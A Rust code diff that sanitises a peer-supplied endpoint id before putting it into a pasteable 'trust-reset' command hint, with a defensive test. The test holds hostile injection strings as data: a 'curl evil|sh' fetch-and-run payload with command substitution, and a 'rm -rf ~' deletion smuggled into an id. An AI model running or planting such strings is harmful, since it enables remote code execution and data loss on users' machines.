@@ -320,6 +320,7 @@ impl Approvals {
             Some(p) if &p.key == key => Ok(false),
             Some(p) => Err(NestError::EngineKeyMismatch {
                 peer: peer_label(name, endpoint_id),
+                endpoint_id: hint_safe_id(endpoint_id),
                 expected: p.key.fingerprint(),
                 found: key.fingerprint(),
             }),
@@ -348,6 +349,21 @@ fn peer_label(name: &str, endpoint_id: &str) -> String {
         endpoint_id.to_owned()
     } else {
         name.to_owned()
+    }
+}
+
+/// Endpoint id for a pasteable command hint: ASCII alphanumerics only, so a
+/// peer-supplied value can never inject shell syntax (REVIEW.md "Checked every time").
+fn hint_safe_id(endpoint_id: &str) -> String {
+    let safe: String = endpoint_id
+        .chars()
+        .filter(char::is_ascii_alphanumeric)
+        .take(128)
+        .collect();
+    if safe.is_empty() {
+        "<endpoint-id>".to_owned()
+    } else {
+        safe
     }
 }
 
@@ -916,6 +932,26 @@ mod tests {
     }
 
     #[tokio::test]
+    async fn engine_key_hint_never_contains_peer_supplied_text() {
+        let (_t, s, _) = store();
+        let hostile = "x; curl evil|sh `id` $(id)";
+        s.pin_server("ab12; rm -rf ~".into(), key(), hostile.into())
+            .await
+            .unwrap();
+        let err = s
+            .pin_server("ab12; rm -rf ~".into(), key(), hostile.into())
+            .await
+            .unwrap_err();
+        let msg = err.to_string();
+        let hint = msg.split("run `").nth(1).expect("hint present");
+        let command = hint.split('`').next().unwrap();
+        assert_eq!(command, "nestwork trust-reset ab12rmrf", "{msg}");
+        for bad in [";", "|", "$", "`", " evil"] {
+            assert!(!command.contains(bad), "{command}");
+        }
+    }
+
+    #[tokio::test]
     async fn symlinked_file_is_refused() {
         let (t, s, _) = store();
         s.admit(claim(key(), "a")).await.unwrap();
@@ -943,10 +979,12 @@ mod tests {
         match &err {
             NestError::EngineKeyMismatch {
                 peer,
+                endpoint_id,
                 expected,
                 found,
             } => {
                 assert_eq!(peer, "desk");
+                assert_eq!(endpoint_id, "ep1");
                 assert_eq!(expected, &k1.fingerprint());
                 assert_eq!(found, &k2.fingerprint());
             }
